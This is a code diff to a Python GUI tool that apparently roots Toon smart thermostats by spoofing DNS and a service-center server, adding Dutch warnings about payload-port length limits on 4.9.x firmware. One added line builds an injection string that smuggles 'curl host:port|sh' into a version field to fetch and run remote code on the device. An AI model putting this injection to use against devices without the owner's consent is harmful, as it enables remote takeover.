@@ -2695,7 +2695,8 @@ class ToonRootGUI:
                         entries.append(
                             (
                                 "warn",
-                                f"[LET OP] Payload-poort TCP/{p_port} is bezet — bij starten wordt automatisch TCP/{fallback_port} gekozen (en in het Toon-script gebruikt).\n",
+                                f"[LET OP] Payload-poort TCP/{p_port} is bezet — bij starten wordt automatisch TCP/{fallback_port} gekozen. "
+                                f"Hierdoor wordt de <Ver>-string >16 tekens (op 4.9.x firmware kan dat te lang zijn; maak zo mogelijk TCP/80 vrij).\n",
                             )
                         )
                     else:
@@ -4435,6 +4436,12 @@ class ToonRootGUI:
             self.btn_selftest.configure(state="normal")
             self._set_step_state("servers", "done")
             self._schedule_stage_watchdog("dns", delay_ms=35000)
+            if payload_port != 80:
+                inj_len = len(f"7.;curl {self.toon_runtime.inject_host}:{payload_port}|sh;;")
+                self._append_log(
+                    f"[LET OP] Payload-poort staat op {payload_port} i.p.v. 80: <Ver>-commando wordt {inj_len} tekens (>16). "
+                    "Op buffer-beperkte Toon 4.9.x firmware werkt alleen poort 80 (16 tekens) betrouwbaar."
+                )
             self.set_status(
                 f"Actief op {laptop_ip} (DNS :53, Service Center :31080, Payload :{payload_port}) — verbind Toon met test-Wi-Fi."
             )
